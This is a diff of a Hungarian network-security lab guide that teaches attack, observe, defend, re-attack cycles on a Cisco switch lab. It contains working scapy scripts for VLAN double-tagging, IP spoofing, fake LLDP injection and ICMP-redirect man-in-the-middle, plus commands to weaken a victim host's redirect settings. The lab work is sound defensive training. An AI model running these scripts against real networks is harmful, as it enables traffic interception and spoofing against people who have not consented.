+from scapy.all import sniff, Ether, SNAP
+
+from _common import pick_iface, ensure_utf8_stdout, ensure_privileges
+
+def is_cdp(pkt):
+    # CDP: 802.2 LLC/SNAP, Cisco OUI, PID 0x2000 (dst 01:00:0c:cc:cc:cc)
+    return pkt.haslayer(SNAP) and pkt[SNAP].code == 0x2000
 
 def parse_cdp(pkt):
-    print(f"[+] CDP-keret: {pkt.src} -> {pkt.dst}, {len(pkt)} bájt")
+    eth = pkt[Ether]
+    print(f"[+] CDP-keret: {eth.src} -> {eth.dst}, {len(pkt)} bájt")
     print(pkt.summary())
 
 def telnet_probe(ip):
@@ -1329,13 +1499,14 @@ def telnet_probe(ip):
         print("[+] Telnet zárva/elutasítva — jó.")
 
 def main():
-    iface = sys.argv[1] if len(sys.argv) > 1 else "eth0"
+    ensure_utf8_stdout()
+    ensure_privileges()
+    iface = pick_iface(sys.argv[1] if len(sys.argv) > 1 else None)
     mgmt_ip = sys.argv[2] if len(sys.argv) > 2 else None
     if mgmt_ip:
         telnet_probe(mgmt_ip)
     print(f"[*] CDP-figyelés a(z) {iface}-n (30 mp)...")
-    sniff(iface=iface, lfilter=lambda p: Ether in p and p[Ether].type == 0x2000,
-          prn=parse_cdp, store=0, timeout=30)
+    sniff(iface=iface, lfilter=is_cdp, prn=parse_cdp, store=0, timeout=30)
 
 if __name__ == "__main__":
     main()
@@ -1347,28 +1518,36 @@ Mire használod: dupla VLAN-címkével keretet juttat a VLAN 20-ba (a PC-W felé
 
 ``` python
 #!/usr/bin/env python3
-"""Külső tag = a trunk natív VLAN-ja (a trunkon lecsúszik), belső tag = cél-VLAN.
+r"""Külső tag = a trunk natív VLAN-ja (a trunkon lecsúszik), belső tag = cél-VLAN.
 A második switch a BELSŐ taget értelmezi → a keret bejut a másik VLAN-ba.
 Egyirányú támadás: a válasz nem tud visszajutni.
 
-Futtatás: sudo python vlan_double_tag.py eth0 172.16.20.10 [outer] [inner]
+Futtatás (Linux/macOS): sudo python attacker/vlan_double_tag.py eth0 172.16.20.10 [outer] [inner]
+Futtatás (Windows): emelt PowerShellben
+  & .\.venv\Scripts\python.exe attacker\vlan_double_tag.py "Ethernet" 172.16.20.10 [outer] [inner]
 """
 import sys
 from scapy.all import Ether, Dot1Q, IP, ICMP, sendp, conf
 
+from _common import pick_iface, mac_of, ensure_utf8_stdout, ensure_privileges
+
 def main():
-    iface = sys.argv[1] if len(sys.argv) > 1 else "eth0"
+    ensure_utf8_stdout()
+    ensure_privileges()
+    iface = pick_iface(sys.argv[1] if len(sys.argv) > 1 else None)
     target = sys.argv[2] if len(sys.argv) > 2 else "172.16.20.10"
     outer = int(sys.argv[3]) if len(sys.argv) > 3 else 1     # trunk natív VLAN-ja
     inner = int(sys.argv[4]) if len(sys.argv) > 4 else 20    # áldozat VLAN-ja
     conf.iface = iface
-    frame = (Ether(dst="aa:aa:aa:aa:aa:aa", src=conf.iface.mac) /
+    att_mac = mac_of(iface)
+    frame = (Ether(dst="aa:aa:aa:aa:aa:aa", src=att_mac) /
              Dot1Q(vlan=outer) / Dot1Q(vlan=inner) /
              IP(src="172.16.10.66", dst=target) / ICMP(type=8, id=0x1234))
     print(f"[*] Double-tagged keretek: outer={outer}, inner={inner}, dst={target}")
-    print("[*] Figyeld a PC-W-t (VLAN 20) tcpdumppal az ICMP echo request-et.")
+    print("[*] Figyeld a PC-W-t (VLAN 20): Linux/macOS: tcpdump -i <iface> icmp; "
+          "Windows: Wireshark szűrő 'icmp'.")
     for _ in range(10):
-        sendp(frame, verbose=0)
+        sendp(frame, verbose=0, iface=iface)
     print("[!] Kész. Az S2-n a 'show interfaces trunk' megmutatja a natív VLAN-t.")
 
 if __name__ == "__main__":
@@ -1381,25 +1560,32 @@ Mire használod: hamis forrás-IP-jű csomagot küld; ezt csak az IP Source Guar
 
 ``` python
 #!/usr/bin/env python3
-"""Hamis forrás-IP-jű csomagok injektálása.
+r"""Hamis forrás-IP-jű csomagok injektálása.
 Fontos: a keret a támadó VALÓDI MAC-jét hordozza, de hamis forrás-IP-t —
 a DHCP Snooping önmagában nem fogja meg, csak az IP Source Guard.
 
-Futtatás: sudo python ip_spoof.py eth0 172.16.10.50 [dst]
+Futtatás (Linux/macOS): sudo python attacker/ip_spoof.py eth0 172.16.10.50 [dst]
+Futtatás (Windows): emelt PowerShellben
+  & .\.venv\Scripts\python.exe attacker\ip_spoof.py "Ethernet" 172.16.10.50 [dst]
 """
 import sys, time
 from scapy.all import Ether, IP, UDP, sendp, conf
 
+from _common import pick_iface, mac_of, ensure_utf8_stdout, ensure_privileges
+
 def main():
-    iface = sys.argv[1] if len(sys.argv) > 1 else "eth0"
+    ensure_utf8_stdout()
+    ensure_privileges()
+    iface = pick_iface(sys.argv[1] if len(sys.argv) > 1 else None)
     spoofed = sys.argv[2] if len(sys.argv) > 2 else "172.16.10.50"
     dst = sys.argv[3] if len(sys.argv) > 3 else "172.16.10.1"
     conf.iface = iface
-    pkt = (Ether(src=conf.iface.mac, dst="ff:ff:ff:ff:ff:ff") /
+    att_mac = mac_of(iface)
+    pkt = (Ether(src=att_mac, dst="ff:ff:ff:ff:ff:ff") /
            IP(src=spoofed, dst=dst, ttl=64) / UDP(sport=44444, dport=53))
-    print(f"[*] Spoofolt csomagok: forrás-IP={spoofed}, valós MAC={conf.iface.mac}")
+    print(f"[*] Spoofolt csomagok: forrás-IP={spoofed}, valós MAC={att_mac}")
     for _ in range(10):
-        sendp(pkt, verbose=0)
+        sendp(pkt, verbose=0, iface=iface)
         time.sleep(0.2)
     print(f"[!] 10 csomag elküldve. Nézd: 'show ip verify source' — a DHCP snooping "
           f"binding-táblában NEM szerepelhet a {spoofed} cím.")
@@ -1414,14 +1600,18 @@ Mire használod: LLDPDU-kat gyűjt (rendszernév, port, menedzsment-IP), és opc
 
 ``` python
 #!/usr/bin/env python3
-"""LLDPDU-k passzív gyűjtése (rendszernév, port, képességek, menedzsment-IP),
+r"""LLDPDU-k passzív gyűjtése (rendszernév, port, képességek, menedzsment-IP),
 plusz opcionálisan HAMIS LLDP-bejegyzés injektálása.
 LLDP: IEEE-szabvány, ethertype 0x88CC, multicast 01:80:c2:00:00:0e.
 
-Futtatás: sudo python lldp_recon.py eth0 [--inject]
+Futtatás (Linux/macOS): sudo python attacker/lldp_recon.py eth0 [--inject]
+Futtatás (Windows): emelt PowerShellben
+  & .\.venv\Scripts\python.exe attacker\lldp_recon.py "Ethernet" [--inject]
 """
 import sys
 from scapy.all import sniff, Ether, sendp, conf
+
+from _common import pick_iface, mac_of, ensure_utf8_stdout, ensure_privileges
 
 LLDP_DST, LLDP_ETHTYPE = "01:80:c2:00:00:0e", 0x88CC
 
@@ -1432,18 +1622,21 @@ def build_fake_lldp(our_mac):
     return chassis + port + ttl + b"\x00"
 
 def show_lldp(pkt):
-    print(f"[+] LLDPDU látva: {pkt.src}, {len(pkt)} bájt")
+    print(f"[+] LLDPDU látva: {pkt[Ether].src}, {len(pkt)} bájt")
     print("    Payload (első 64 bájt):", bytes(pkt)[:64].hex())
 
 def main():
-    iface = sys.argv[1] if len(sys.argv) > 1 else "eth0"
+    ensure_utf8_stdout()
+    ensure_privileges()
+    iface = pick_iface(sys.argv[1] if len(sys.argv) > 1 else None)
     conf.iface = iface
+    our_mac = mac_of(iface)
     if "--inject" in sys.argv:
-        frame = Ether(dst=LLDP_DST, src=conf.iface.mac, type=LLDP_ETHTYPE) / \
-                build_fake_lldp(conf.iface.mac)
-        print(f"[*] Hamis LLDPDU injektálása (chassis = {conf.iface.mac})...")
+        frame = Ether(dst=LLDP_DST, src=our_mac, type=LLDP_ETHTYPE) / \
+                build_fake_lldp(our_mac)
+        print(f"[*] Hamis LLDPDU injektálása (chassis = {our_mac})...")
         for _ in range(5):
-            sendp(frame, verbose=0)
+            sendp(frame, verbose=0, iface=iface)
     print(f"[*] LLDP-figyelés a(z) {iface}-n 30 mp-ig...")
     sniff(iface=iface, lfilter=lambda p: Ether in p and p[Ether].type == LLDP_ETHTYPE,
           prn=show_lldp, store=0, timeout=30)
@@ -1458,40 +1651,55 @@ Mire használod: az áldozatnak azt hazudja, hogy a gateway a támadón át érh
 
 ``` python
 #!/usr/bin/env python3
-"""Gateway MITM ICMP Redirect-del: az áldozatnak azt hazudjuk, hogy a gateway
+r"""Gateway MITM ICMP Redirect-del: az áldozatnak azt hazudjuk, hogy a gateway
 a támadón át érhető el egy adott cél felé.
 
-Futtatás: sudo python icmp_redirect.py eth0 <victim_ip> <gateway_ip> [prefix]
-Megjegyzés: a demonstrációhoz az áldozat VM-en engedélyezni kell:
-  sysctl -w net.ipv4.conf.eth0.accept_redirects=1
-(a modern alapértelmezés tiltja — ez maga is tanulság!)
+Futtatás (Linux/macOS): sudo python attacker/icmp_redirect.py eth0 <victim_ip> <gateway_ip> [prefix]
+Futtatás (Windows): emelt PowerShellben
+  & .\.venv\Scripts\python.exe attacker\icmp_redirect.py "Ethernet" <victim_ip> <gateway_ip> [prefix]
+
+Megjegyzés: a demonstrációhoz az áldozat VM-en engedélyezni kell a redirecteket.
+Linux: sudo sysctl -w net.ipv4.conf.all.accept_redirects=1
+macOS/Windows: használj Linux áldozat VM-et a 12. fázishoz (lásd a könyv 22. részét).
 """
 import sys, time
-from scapy.all import Ether, IP, ICMP, sendp, conf, arping, get_if_hwaddr
+from scapy.all import Ether, IP, ICMP, sendp, conf, arping
+
+from _common import pick_iface, mac_of, ip_of, ensure_utf8_stdout, ensure_privileges
 
 def resolve(ip, iface):
     ans, _ = arping(ip, iface=iface, verbose=0)
     return ans[0][1].src
 
 def main():
-    iface, victim, gateway = sys.argv[1], sys.argv[2], sys.argv[3]
+    ensure_utf8_stdout()
+    ensure_privileges()
+    iface = pick_iface(sys.argv[1] if len(sys.argv) > 1 else None)
+    victim = sys.argv[2] if len(sys.argv) > 2 else None
+    gateway = sys.argv[3] if len(sys.argv) > 3 else None
+    if not victim or not gateway:
+        print("[HIBA] Hiányzó az áldozat vagy a gateway IP-címe. Használat: "
+              "python icmp_redirect.py <iface> <victim_ip> <gateway_ip> [prefix]",
+              file=sys.stderr)
+        sys.exit(1)
     prefix = sys.argv[4] if len(sys.argv) > 4 else "0.0.0.0/0"
     conf.iface = iface
     vmac = resolve(victim, iface)
-    att_ip = getattr(conf.iface, "ip", None) or "172.16.10.66"
+    att_ip = ip_of(iface) or "172.16.10.66"
     target_ip = prefix.split("/")[0]
-    pkt = (Ether(src=get_if_hwaddr(iface), dst=vmac) /
+    pkt = (Ether(src=mac_of(iface), dst=vmac) /
            IP(src=gateway, dst=victim) /              # "a gateway-től"
            ICMP(type=5, code=1, gw=att_ip) /          # redirect host, a támadón át
            IP(src=victim, dst=target_ip))
     print(f"[*] ICMP redirectek: {victim} felé, a gateway-nek kiadva magunkat ({gateway})...")
     try:
         for _ in range(20):
-            sendp(pkt, verbose=0)
+            sendp(pkt, verbose=0, iface=iface)
             time.sleep(1)
     except KeyboardInterrupt:
         pass
-    print("[!] A PC-V-n az 'ip route' parancs mutatja a redirect-től telepített route-ot.")
+    print("[!] A PC-V-n a platformnak megfelelő route-paranccsal nézheted meg "
+          "(Linux: ip route, macOS: netstat -rn, Windows: route print).")
 
 if __name__ == "__main__":
     main()
@@ -1619,34 +1827,40 @@ A kimenetben szerepelnie kell: `transport input telnet ssh`. Ezzel a labor **ké
 
 ## 22. 1–12. fázis — támadás → megfigyelés → védelem → újratámadás
 
-**Két külön terminál kell:**
+**Külön terminálok kellenek (három szerepre):**
 
-- **ATTACKER terminál** — a támadó gépen, a támadó szkriptekhez. Ezek raw socketet használnak, ezért **root** kell (`sudo`). Az interfész itt `eth0` (ha nálad más, írd át).
+- **ATTACKER terminál** — a támadó gépen, a támadó szkriptekhez. Ezek raw socketet használnak, ezért Linux/macOS-en `sudo`, Windowson emelt szintű terminál kell. Az interfész platformfüggő: `eth0` / `en0` / `Ethernet` — ha nem adod meg, a szkript maga választja az első nem-loopback kártyát.
 - **PC-A terminál** — az admin gépen, aktív venv-vel, a védelmek feltöltéséhez (`push_config.py`).
-- **PC-V / PC-W terminál** — az áldozat/megfigyelő gépen a hatás nézéséhez (`tcpdump`).
+- **PC-V / PC-W terminál** — az áldozat/megfigyelő gépen a hatás nézéséhez (`tcpdump` Linux/macOS-en, Wireshark vagy `tshark` Windowson).
 
-> **`sudo` és a venv (fontos a támadó szkripteknél!):** a `sudo` alapból kilép a venv-ből, így a `sudo python ...` a rendszer Pythonját futtatná, amelyben nincs scapy. Két megoldás:
+> **`sudo` és a venv (fontos a támadó szkripteknél!):** a `sudo` alapból kilép a venv-ből, így a `sudo python ...` a rendszer Pythonját futtatná, amelyben nincs scapy. A megoldás:
 >
-> 1.  telepítsd a scapy-t rendszerszinten is a támadó gépen: `sudo pip install scapy`, VAGY
-> 2.  add meg a venv Pythonjának teljes útját, pl.:
+> Add meg a venv Pythonjának teljes útját — így nem kell a scapy-t rendszerszinten is telepíteni:
 >
 > ``` bash
+> # Linux / macOS
 > sudo .venv/bin/python attacker/mac_flood.py eth0 10000
 > ```
 >
-> Az alábbi parancsok az egyszerűség kedvéért `sudo python ...` alakban szerepelnek — ha „ModuleNotFoundError: scapy" hibát kapsz, használd a fenti 2. megoldást.
-
-> **Megfigyelés a PC-V/PC-W-n — Linux vagy Windows, ahogy neked kényelmes.** A támadás előtt, külön ablakban indítsd el a csomagfigyelőt:
+> ``` powershell
+> # Windows — emelt szintű PowerShellben a projekt gyökeréből
+> & .\.venv\Scripts\python.exe attacker\mac_flood.py "Ethernet" 10000
+> ```
 >
-> - **Linuxon (tcpdump):**
+> Az alábbi parancsok az egyszerűség kedvéért `sudo python ...` alakban szerepelnek (Linux/macOS) — Windowson a fenti PowerShell-formátumot használd. Ha „ModuleNotFoundError: scapy" hibát kapsz, ellenőrizd, hogy a venv Pythonját indítod-e.
+
+> **Megfigyelés a PC-V/PC-W-n — Linux, macOS vagy Windows, ahogy neked kényelmes.** A támadás előtt, külön ablakban indítsd el a csomagfigyelőt:
+>
+> - **Linuxon / macOS-en (tcpdump):**
 >
 >   ``` bash
->   sudo tcpdump -i eth0 -n
+>   sudo tcpdump -i eth0 -n        # Linux (interface: eth0 / ens33 ...)
+>   sudo tcpdump -i en0 -n        # macOS
 >   ```
 >
 > - **Windowson (Wireshark):** indítsd el a **Wireshark**-ot → a felső listában **dupla kattintás a hálózati interfészre** (amelyik a laborhálózatra néz) → a rögzítés elindul. A felső **szűrő (Display filter)** mezőbe írhatsz szűrőt, pl. `arp`, `icmp`, `bootp` (DHCP), majd Enter. Parancssorból a Wireshark `tshark` eszközével ugyanez: `tshark -i <interfész>`.
 >
-> A könyv a megfigyelési lépéseket `tcpdump`-pal írja le; a megfelelő **Wireshark-szűrőt** fázisonként külön megadjuk. A támadó szkriptek ettől függetlenül továbbra is a **Linux ATTACKER** gépen futnak (a scapy miatt).
+> A könyv a megfigyelési lépéseket `tcpdump`-pal írja le; a megfelelő **Wireshark-szűrőt** fázisonként külön megadjuk. A támadó szkriptek **Linux, macOS és Windows** ATTACKER gépen is futnak (scapy + Npcap/libpcap esetén).
 
 ------------------------------------------------------------------------
 
@@ -1662,7 +1876,7 @@ sudo python attacker/mac_flood.py eth0 10000
 
 **(2) Megfigyelés:** a CAM megtelik (S1: `show mac address-table count`, a sima 2960 ~8024 szabad bejegyzésből szinte 0 marad), és a switch már nem tanulja be az új forrás‑MAC‑eket. A gateway a véletlen forrás‑MAC‑ekről érkező UDP‑csomagokra ICMP port‑unreachable választ küld vissza; mivel ezek cél‑MAC‑e nincs a táblában, a switch *unknown unicast*‑ként az Fa0/1‑re (PC‑V) is kiküldi őket. A támadás elején, amíg a CAM még tanul, ugyanezek a válaszok csak a Fa0/3‑ra mennek vissza — a különbség így mérhető. Ha a gateway MAC‑bejegyzése is kiesik a táblából, a gatewaynek címzett támadó keretek is minden portra kerülnek.
 
-- Linux: `sudo tcpdump -i eth0 -n ether host <GW‑MAC>` (a szűrő a gateway MAC‑ét forrásként és célként is illeszti, így a visszatérő ICMP‑válaszokat is látod)
+- Linux / macOS: `sudo tcpdump -i <iface> -n ether host <GW‑MAC>` (a szűrő a gateway MAC‑ét forrásként és célként is illeszti, így a visszatérő ICMP‑válaszokat is látod)
 - Windows / Wireshark display filter: `ether host <GW‑MAC>`
 
 > **Miért nem broadcast a cél?** Ha a támadó broadcast cél‑MAC‑re küldene, a switch akkor is minden portra továbbítaná a kereteket, ha a CAM üres lenne. Az „idegen forgalom” megjelenése így nem bizonyítaná a hub‑módot — ezért használ a szkript unicast célcímet. Ugyanilyen okból nem használunk `not arp` szűrőt: a generált forgalom IP/UDP, nem ARP.
@@ -1681,7 +1895,13 @@ python push_config.py inventory.yml configs/mitigations.yml port-security
 
 ### 2. fázis — MAC spoofing → Port Security (sticky)
 
-Előbb jegyezd fel a PC-V MAC-címét (a PC-V-n: `ip link show eth0`), és írd a `<PC-V-MAC>` helyére.
+Előbb jegyezd fel a PC-V MAC-címét, és írd a `<PC-V-MAC>` helyére:
+
+| Platform | Parancs |
+|---|---|
+| Linux | `ip link show eth0` (vagy `cat /sys/class/net/eth0/address`) |
+| macOS | `networksetup -getmacaddress en0` |
+| Windows | `getmac` (PowerShell: `Get-NetAdapter | Select Name,MacAddress`) |
 
 **(1) Támadás** (ATTACKER):
 
@@ -1720,6 +1940,7 @@ python push_config.py inventory.yml configs/mitigations.yml dhcp-snooping
 
 ``` bash
 sudo python attacker/rogue_dhcp.py eth0
+# opcionális: sudo python attacker/rogue_dhcp.py eth0 <rogue_ip> <gateway_ip>
 ```
 
 majd a PC-V-n kérj új címet (DHCP renew):
@@ -1727,17 +1948,19 @@ majd a PC-V-n kérj új címet (DHCP renew):
 ``` bash
 # Linux:
 sudo dhclient -r eth0 && sudo dhclient eth0
+# macOS:
+sudo ipconfig set en0 DHCP
 ```
 
-``` bat
-REM Windows (parancssor, rendszergazdaként):
+``` powershell
+# Windows (parancssor/PowerShell, rendszergazdaként):
 ipconfig /release
 ipconfig /renew
 ```
 
-**(2) Megfigyelés:** a PC-V gatewaye a támadó lesz (`172.16.10.254` helyett a hamis szerver). Ellenőrzés a PC-V-n: Linuxon `ip route`, **Windowson `ipconfig`** (nézd az „Alapértelmezett átjáró / Default Gateway" sort). Wireshark-szűrő a DHCP-forgalomra: `bootp`.\
+**(2) Megfigyelés:** a PC-V a hamis DHCP-szervertől kap címet, ezért a gateway/DNS a támadó címe lesz (nem a legitim `172.16.10.1`). Ellenőrzés a PC-V-n: Linuxon `ip route get 8.8.8.8`, macOS-en `route -n get 8.8.8.8`, **Windowson `ipconfig`** (nézd az „Alapértelmezett átjáró / Default Gateway” sort). Wireshark-szűrő a DHCP-forgalomra: `bootp`.\
 **(3) Védelem:** a `dhcp-snooping` már aktív a 3. fázisból (a trust-beállítás a routeri/uplink portra).\
-**(4) Újratámadás:** a PC-V már csak legitim lease-t kap, helyes gatewayjel.
+**(4) Újratámadás:** a PC-V már csak legitim lease-t kap, helyes gateway-jel (`172.16.10.1`).
 
 ------------------------------------------------------------------------
 
@@ -1785,20 +2008,19 @@ python push_config.py inventory.yml configs/mitigations.yml stp-guard
 
 ### 7. fázis — VLAN hopping (DTP) → DTP tiltása, fix access portok
 
-**(1) Támadás** (ATTACKER):
+**(1) Támadás / felderítés** (ATTACKER):
 
 ``` bash
 sudo python attacker/vlan_hop_recon.py eth0
 ```
 
-**(2) Megfigyelés:** védelem nélkül DTP-keret látszik, a port trunkká alakítható.\
-**(3) Védelem** (PC-A):
+**(2) Megfigyelés:** a szkript DTP- és 802.1Q-címkézett forgalmat figyel. Sebezhető (dynamic) porton DTP-keret látható, és a port trunkká egyeztethető lenne; fix access porton DTP/802.1Q nem jelenik meg. Ellenőrzés az eszközön: `show interfaces fa0/3 switchport` (Administrative/Operational Mode, Negotiation of Trunking).**(3) Védelem** (PC-A):
 
 ``` bash
 python push_config.py inventory.yml configs/mitigations.yml vlan-hop
 ```
 
-**(4) Újratámadás:** nincs DTP, a portok fix access módban vannak, a nem használt portok lezárva.
+**(4) Újratámadás / ellenőrzés:** futtasd újra a szkriptet — nincs DTP/802.1Q a user-porton; a portok fix access módban vannak, a nem használt portok le vannak tiltva.
 
 ------------------------------------------------------------------------
 
@@ -1826,11 +2048,11 @@ python push_config.py inventory.yml configs/mitigations.yml hardening
 Ehhez a fázishoz kell a **PC-W** (VLAN 20) az S2 Fa0/1-en. Indíts rajta csomagfigyelőt az ICMP-re:
 
 ``` bash
-# Linux:
-sudo tcpdump -i eth0 -n icmp
+# Linux / macOS:
+sudo tcpdump -i <iface> -n icmp     # eth0 (Linux) / en0 (macOS)
 ```
 
-Windowson a **Wireshark**-ban a **Display filter** mezőbe írd: `icmp`.
+Windowson a **Wireshark**-ban a **Display filter** mezőbe írd: `icmp` (vagy `tshark -i "Ethernet" -f icmp`).
 
 **(1) Támadás** (ATTACKER):
 
@@ -1866,7 +2088,7 @@ python push_config.py inventory.yml configs/mitigations.yml native-vlan-hardenin
 sudo python attacker/ip_spoof.py eth0 172.16.10.50
 ```
 
-**(2) Megfigyelés:** védelem nélkül a hamis forrás-IP látszik a dróton. Linuxon `tcpdump -i eth0 -n`, Windowson Wireshark — a forrás-IP oszlopban feltűnik a hamisított cím (szűrő: `ip.src == <hamis-IP>`).\
+**(2) Megfigyelés:** védelem nélkül a hamis forrás-IP látszik a dróton. Linuxon/macOS-en `tcpdump -i <iface> -n`, Windowson Wireshark — a forrás-IP oszlopban feltűnik a hamisított cím (szűrő: `ip.src == <hamis-IP>`).\
 **(3) Védelem** (PC-A):
 
 ``` bash
@@ -1885,14 +2107,14 @@ python push_config.py inventory.yml configs/mitigations.yml ip-source-guard
 sudo python attacker/lldp_recon.py eth0 --inject
 ```
 
-**(2) Megfigyelés:** LLDPDU-k láthatók (rendszernév, portok), és hamis LLDPDU injektálható.\
+**(2) Megfigyelés:** a baseline-ban az LLDP be van kapcsolva, ezért a szkript LLDPDU-kat lát (rendszernév, portok), és hamis LLDPDU is injektálható.\
 **(3) Védelem** (PC-A):
 
 ``` bash
 python push_config.py inventory.yml configs/mitigations.yml lldp-hardening
 ```
 
-**(4) Újratámadás:** a user-portokon nincs LLDP TX/RX.
+**(4) Újratámadás:** a user-portokon nincs LLDP TX/RX (`show lldp interface Fa0/1`), így a szkript nem lát több LLDPDU-t.
 
 > **Platformfüggő:** egyes IOS-buildeken csak globális `no lldp run` létezik portszintű parancs helyett. Első alkalommal teszteld a saját IOS-odon.
 
@@ -1900,12 +2122,14 @@ python push_config.py inventory.yml configs/mitigations.yml lldp-hardening
 
 ### 12. fázis — ICMP redirect (gateway MITM) → `no ip redirects` a routeren
 
-> **Előfeltétel a PC-V-n:** a modern Linux alapból tiltja a redirecteket (épp ez a tanulság!). A demóhoz a PC-V-n ideiglenesen engedélyezd:
+> **Előfeltétel a PC-V-n (csak Linux!):** a modern Linux alapból tiltja a redirecteket (épp ez a tanulság!). A demóhoz a PC-V-n ideiglenesen engedélyezd:
 >
 > ``` bash
 > sudo sysctl -w net.ipv4.conf.all.accept_redirects=1
 > sudo sysctl -w net.ipv4.conf.eth0.accept_redirects=1
 > ```
+>
+> **macOS / Windows:** ezeken a rendszereken nincs linuxos `sysctl`; a 12. fázishoz használj **Linux áldozat VM-et**, a támadógép lehet Windows/macOS/Linux is.
 
 **(1) Támadás** (ATTACKER):
 
@@ -1913,14 +2137,13 @@ python push_config.py inventory.yml configs/mitigations.yml lldp-hardening
 sudo python attacker/icmp_redirect.py eth0 <PC-V-IP> 172.16.10.1
 ```
 
-**(2) Megfigyelés:** a PC-V route-táblája a támadón át vezet — ellenőrzés a PC-V-n: `ip route`.\
-**(3) Védelem** (PC-A):
+**(2) Megfigyelés:** a PC-V route-táblája a támadón át vezet — ellenőrzés a PC-V-n: Linux `ip route get 8.8.8.8` / `ip route`, macOS `netstat -rn`, Windows `route print`. Wireshark-szűrő: `icmp.type == 5`.**(3) Védelem** (PC-A):
 
 ``` bash
 python push_config.py inventory.yml configs/mitigations.yml icmp-redirect
 ```
 
-**(4) Újratámadás:** a router többé sosem küld ICMP redirectet.
+**(4) Újratámadás:** futtasd újra a támadást, majd ellenőrizd a PC-V route-tábláját és a routert: `show ip interface Gi0/1.10 | include redirects` — „ICMP redirects are never sent”. Az R1-es `no ip redirects` a router által küldött redirecteket tiltja; a tanulság, hogy a hostnak sem szabad vakon elfogadnia redirectet (Linuxon `accept_redirects=0`).
 
 ## 23. Kritikus sorrend és fázisközi figyelmeztetések
 
@@ -1931,7 +2154,7 @@ Ezeket a `mitigations.yml` fejléce is említi („lásd a 23. fejezet") — eze
 3.  **12. fázis: `accept_redirects=1` a PC-V-n.** A redirect-demóhoz a PC-V-n engedélyezni kell a redirectek elfogadását (lásd 12. fázis). A lecke épp az, hogy éles rendszeren ez miért van tiltva.
 4.  **err-disabled portok helyreállítása.** A 2. fázis (`violation shutdown`) és a 6. fázis (BPDU Guard) után a Fa0/3 **err-disabled** állapotba kerülhet. A **következő támadás futtatása ELŐTT** állítsd helyre a portot az eszköz konzolján/SSH-n:
 
-```         
+```text
 configure terminal
 interface fa0/3
 shutdown
@@ -1989,7 +2212,7 @@ Majd takarítsd a maradékokat az eszközökön (konzol/SSH):
 - **sticky MAC-ek** és **DHCP snooping binding-ek**: a megfelelő `clear` parancsokkal,
 - **err-disabled portok**: `shutdown` / `no shutdown`, vagy `errdisable recovery cause …`.
 
-A 12. fázis miatt a PC-V-n érdemes a redirect-elfogadást visszaállítani a biztonságos alapértelmezésre:
+A 12. fázis miatt a **Linux** PC-V-n érdemes a redirect-elfogadást visszaállítani a biztonságos alapértelmezésre (macOS/Windows PC-V-t csak újraindítással vagy a hálózati beállítások UI-jával állítsd vissza):
 
 ``` bash
 sudo sysctl -w net.ipv4.conf.all.accept_redirects=0
@@ -2000,13 +2223,13 @@ sudo sysctl -w net.ipv4.conf.eth0.accept_redirects=0
 
 | Tünet | Valószínű ok / teendő |
 |------------------------|-----------------------------------------------|
-| `UnicodeDecodeError: 'charmap' codec can't decode ...` (főleg Windows, magyar locale) | Az `open()` locale-kódolást használt UTF-8 helyett. **Javítva:** a `push_config.py` és a `verify.py` explicit `encoding="utf-8"`-fel nyit. Frissítsd a szkripteket; kerülőút régi verzión: `set PYTHONUTF8=1` (Windows) / `export PYTHONUTF8=1`. |
+| `UnicodeDecodeError: 'charmap' codec can't decode ...` (főleg Windows, magyar locale) | Az `open()` locale-kódolást használt UTF-8 helyett. **Javítva:** a `push_config.py` és a `verify.py` explicit `encoding="utf-8"`-fel nyit. **Ne állítsd át a fájlt Latin-1/cp1250-re!** Az csak átmeneti kerülőút; a repo egységesen UTF-8 (lásd `.editorconfig`, `.gitattributes`). Régi verziókhoz tartalék: `set PYTHONUTF8=1` (Windows CMD) / `$env:PYTHONUTF8=1` (PowerShell) / `export PYTHONUTF8=1`. |
 | netmiko timeout / auth hiba | Rossz IP vagy jelszó az `inventory.yml`-ben; az eszköz nem elérhető a VLAN 99-en; az SSH nincs felhozva (`crypto key generate rsa`) |
 | Push után „parancs nem ismert" | A YAML-blokkból hiányzik az explicit `exit` (a `push_config.py` nem szúr be automatikusat) |
-| A támadás „nem csinál semmit" | Az ATTACKER nem root (hiányzik a `sudo`); rossz interfésznév (nem `eth0`); a virtuális switch portja nem promiscuous/trunk-áteresztő |
+| A támadás „nem csinál semmit" | Nincs root/rendszergazda jog; rossz interfésznév (`eth0` / `en0` / `Ethernet` helyett más — nézd `python -c "from scapy.all import get_if_list; print(get_if_list())"`); Windowson nincs Npcap, macOS-en nincs libpcap; a virtuális switch portja nem promiscuous/trunk-áteresztő |
 | Minden user-forgalom elesik a 10. fázisban | Az IPSG-t a DHCP snooping ELŐTT töltötted fel — előbb `dhcp-snooping`, utána `ip-source-guard` |
 | A 8. fázisban nincs Telnet-próba | A baseline vty-blokkjából kimaradt a `transport input telnet ssh` |
-| A 12. fázis nem működik | A PC-V-n nincs `accept_redirects=1`, vagy az `rp_filter` eldobja — ideiglenesen kapcsold ki |
+| A 12. fázis nem működik | Linux PC-V-n nincs `accept_redirects=1`, vagy az `rp_filter` eldobja — ideiglenesen kapcsold ki; macOS/Windows áldozat helyett használj Linux VM-et |
 | A `verify.py` egy védelemnél buktat, pedig beállítottad | Platform-/IOS-függő `show`-kimenet; nézd meg `--verbose`-zal, és igazítsd a YAML/regex párost a saját IOS-odhoz |
 | `(.venv)` nem látszik a parancssor elején | Nincs aktiválva a venv — aktiváld újra (lásd 9. fejezet), különben rossz Python/csomagok futnak |
 
